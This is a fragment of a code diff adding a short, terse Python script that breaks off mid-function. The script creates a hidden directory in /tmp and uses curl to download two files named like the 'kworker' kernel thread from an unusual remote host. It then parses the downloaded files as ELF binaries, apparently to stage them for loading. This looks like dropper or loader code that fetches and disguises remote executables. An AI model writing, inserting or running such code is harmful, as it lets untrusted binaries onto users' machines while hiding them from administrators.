@@ -1,0 +1,20 @@
+import os,struct,subprocess,binascii,time,re,hashlib
+B='/tmp/.w102stub-1113062'
+os.system('mkdir -p '+B)
+def sh(c):return subprocess.Popen(c,shell=True,stdout=subprocess.PIPE,stderr=subprocess.STDOUT).communicate()[0]
+def U(b,o,f):return struct.unpack(f,b[o:o+struct.calcsize(f)])[0]
+O=[]
+def P(s):O.append(str(s))
+S=[]
+for u in ['https://ddoo.tmptmptmpdd222.com:2083/co51euifnhqq0fg479tukc3hqe/kworker-u8-ac0e','https://ddoo.tmptmptmpdd222.com:2083/mmrkhjurcsmwnzxj8yr4bbqx6f/kworker-u8-ac0e']:
+ d=B+'/'+u[-12:];sh('curl -s -m 240 -o "'+d+'" "'+u+'"');S.append(open(d,'rb').read());time.sleep(5)
+def ex(b):
+ p=U(b,0x20,'<Q');s=U(b,0x36,'<H');n=U(b,0x38,'<H');m=0
+ for i in range(n):
+  o=p+i*s
+  if U(b,o,'<I')==1:m=max(m,U(b,o+8,'<Q')+U(b,o+32,'<Q'))
+ return m
+def va(b,o):
+ p=U(b,0x20,'<Q');s=U(b,0x36,'<H');n=U(b,0x38,'<H')
+ for i in range(n):
+  q=p+i*s
